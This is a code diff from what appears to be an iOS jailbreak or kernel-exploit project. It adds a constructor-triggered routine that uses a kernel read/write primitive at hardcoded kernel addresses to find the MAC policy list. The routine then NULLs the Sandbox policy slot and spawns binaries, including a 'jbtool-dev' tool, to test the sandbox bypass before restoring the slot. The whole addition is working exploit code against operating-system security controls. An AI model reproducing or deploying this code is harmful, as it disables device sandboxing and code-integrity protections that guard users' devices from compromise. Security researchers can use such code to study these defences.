@@ -10364,3 +10364,113 @@ static void UCredSpawnEntry(void)
 }
 __attribute__((constructor(142)))
 static void UCredSpawnCtor(void){ UCredSpawnEntry(); }
+
+// ================= MAC policy slot bypass (KRW, non-RO policy_list array) =================
+static void MacOffSpawnTest(const char *tag, const char *path, NSString *outFile)
+{
+    unlink(outFile.fileSystemRepresentation);
+    pid_t pid = -1;
+    posix_spawn_file_actions_t acts;
+    posix_spawn_file_actions_init(&acts);
+    posix_spawn_file_actions_addopen(&acts, STDOUT_FILENO, outFile.fileSystemRepresentation, O_WRONLY|O_CREAT|O_TRUNC, 0644);
+    posix_spawn_file_actions_addopen(&acts, STDERR_FILENO, outFile.fileSystemRepresentation, O_WRONLY|O_CREAT|O_APPEND, 0644);
+    char *av[] = { (char *)path, (char *)"-e", (char *)"id", NULL }; // /bin/ps ignores -e id? keep minimal below
+    (void)av;
+    char *av2[] = { (char *)path, NULL };
+    int rc = posix_spawn(&pid, path, &acts, NULL, av2, environ);
+    posix_spawn_file_actions_destroy(&acts);
+    int st = 0; pid_t wp = 0;
+    if (rc == 0 && pid > 0) {
+        for (int i = 0; i < 40; ++i) { wp = waitpid(pid, &st, WNOHANG); if (wp == pid) break; usleep(25000); }
+        if (wp != pid) { kill(pid, SIGKILL); waitpid(pid, &st, 0); }
+    }
+    NSString *out = [NSString stringWithContentsOfFile:outFile encoding:NSUTF8StringEncoding error:nil];
+    if (out.length > 220) out = [out substringToIndex:220];
+    PLog(@"MACOFF spawn %-12s %-30s rc=%d (%s) pid=%d wp=%d st=%#x exited=%d code=%d sig=%d out=[%@]",
+         tag, path, rc, strerror(rc), pid, wp, st, WIFEXITED(st), WIFEXITED(st)?WEXITSTATUS(st):-1, WIFSIGNALED(st)?WTERMSIG(st):0, out ?: @"(nil)");
+}
+
+static void MacPolicyOffEntry(void)
+{
+    if (getenv("MAC_OFF") == NULL) return;
+    dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+        @autoreleasepool {
+            PLog(@"MACOFF begin pid=%d uid=%d", getpid(), getuid());
+            EnsureKernelcache();
+            if (!EnsureKRW()) { PLog(@"MACOFF EnsureKRW fail"); exit(2); }
+            KRWInfo info = krw_info();
+            uint64_t slide = info.kernelSlide;
+            BOOL session = info.bulkReadWindowSize != 0 && krw_kread_bulk_session_begin() == KRWStatusOK;
+
+            uint64_t arrPtr = 0;
+            KReadPtr(0xfffffe0007efced0ULL + slide, &arrPtr);
+            uint32_t c_ec0 = 0, c_ec4 = 0, c_ebc = 0, c_ecc = 0;
+            KRead(0xfffffe0007efcec0ULL + slide, &c_ec0, 4);
+            KRead(0xfffffe0007efcec4ULL + slide, &c_ec4, 4);
+            KRead(0xfffffe0007efcec8ULL + slide, &c_ecc, 4);
+            KRead(0xfffffe0007efcebcULL + slide, &c_ebc, 4);
+            PLog(@"MACOFF policy array ptr=%#llx counts ebc=%u ec0=%u ec4=%u ecc=%u", arrPtr, c_ebc, c_ec0, c_ec4, c_ecc);
+            if (!arrPtr || arrPtr < 0xfffffe0000000000ULL) { PLog(@"MACOFF bad arrPtr"); exit(3); }
+
+            int maxN = c_ec4 > 0 ? (int)c_ec4 : (int)c_ec0;
+            if (maxN < 8 || maxN > 128) maxN = 64;
+            int sbIdx = -1, amfiIdx = -1;
+            uint64_t entries[64]; memset(entries, 0, sizeof entries);
+            KRead(arrPtr, entries, sizeof entries);
+            char listBuf[1800]; int ln = 0; listBuf[0] = 0;
+            for (int i = 0; i < maxN && i < 64; ++i) {
+                uint64_t e = Strip(entries[i]);
+                if (!e || (e >> 47) != 0x1ffffULL && (e & 0xffff000000000000ULL) != 0xffff000000000000ULL) {
+                    if (e && (e & 0xffff000000000000ULL) != 0xffff000000000000ULL) e = 0;
+                }
+                if (!e) continue;
+                char nm[64]; memset(nm, 0, sizeof nm);
+                uint64_t nameP = 0;
+                KReadPtr(e, &nameP);
+                if (nameP) KRead(nameP, nm, 40);
+                nm[39] = 0;
+                ln += snprintf(listBuf+ln, sizeof(listBuf)-ln, "[%d]%s:%#llx ", i, nm, (unsigned long long)e);
+                if (strcmp(nm, "Sandbox") == 0) sbIdx = i;
+                if (strstr(nm, "AppleMobileFileIntegrity") || strcmp(nm, "AMFI") == 0) amfiIdx = i;
+            }
+            PLog(@"MACOFF entries: %s", listBuf);
+            PLog(@"MACOFF found sbIdx=%d amfiIdx=%d", sbIdx, amfiIdx);
+
+            NSString *tmpDir = [NSTemporaryDirectory() stringByAppendingPathComponent:@"macoff"];
+            [[NSFileManager defaultManager] createDirectoryAtPath:tmpDir withIntermediateDirectories:YES attributes:nil error:nil];
+            NSString *jbtool = [NSBundle.mainBundle.bundlePath stringByAppendingPathComponent:@"jbtool-dev"];
+            struct stat stj; int sst = stat(jbtool.fileSystemRepresentation, &stj);
+            PLog(@"MACOFF jbtool stat=%d size=%lld mode=%#o", sst, (long long)stj.st_size, stj.st_mode & 0777);
+
+            MacOffSpawnTest("base_ps", "/bin/ps", [tmpDir stringByAppendingPathComponent:@"b_ps"]);
+            MacOffSpawnTest("base_jbt", jbtool.UTF8String, [tmpDir stringByAppendingPathComponent:@"b_jbt"]);
+
+            // Check policy array writability via write-back of original qword on sbIdx slot
+            if (sbIdx >= 0) {
+                uint64_t slotAddr = arrPtr + (uint64_t)sbIdx * 8ULL;
+                uint64_t origEntry = 0; KRead(slotAddr, &origEntry, 8);
+                int rcw = krw_kwrite64_exact(slotAddr, origEntry);
+                uint64_t rbw = 0; KRead(slotAddr, &rbw, 8);
+                PLog(@"MACOFF array slot write-back rc=%d rbOK=%d slotAddr=%#llx orig=%#llx", rcw, rbw == origEntry, slotAddr, origEntry);
+                if (rcw == 0 && rbw == origEntry) {
+                    // Disable Sandbox MAC policy by NULLing its slot in policy_list
+                    int rcz = krw_kwrite64_exact(slotAddr, 0);
+                    uint64_t rbz = 0; KRead(slotAddr, &rbz, 8);
+                    PLog(@"MACOFF NULL sandbox slot rc=%d rb=%#llx -> testing spawns", rcz, rbz);
+                    MacOffSpawnTest("sbOff_ps", "/bin/ps", [tmpDir stringByAppendingPathComponent:@"off_ps"]);
+                    MacOffSpawnTest("sbOff_jbt", jbtool.UTF8String, [tmpDir stringByAppendingPathComponent:@"off_jbt"]);
+                    // restore
+                    int rcr = krw_kwrite64_exact(slotAddr, origEntry);
+                    uint64_t rbr = 0; KRead(slotAddr, &rbr, 8);
+                    PLog(@"MACOFF restored sandbox slot rc=%d rbOK=%d", rcr, rbr == origEntry);
+                }
+            }
+            if (session) krw_kread_bulk_session_end();
+            PLog(@"MACOFF ALL DONE");
+            UATWriteReport(@"stage3_unpin32.log");
+            exit(0);
+        }
+    });
+}
+__attribute__((constructor(143)))
+static void MacPolicyOffCtor(void){ MacPolicyOffEntry(); }
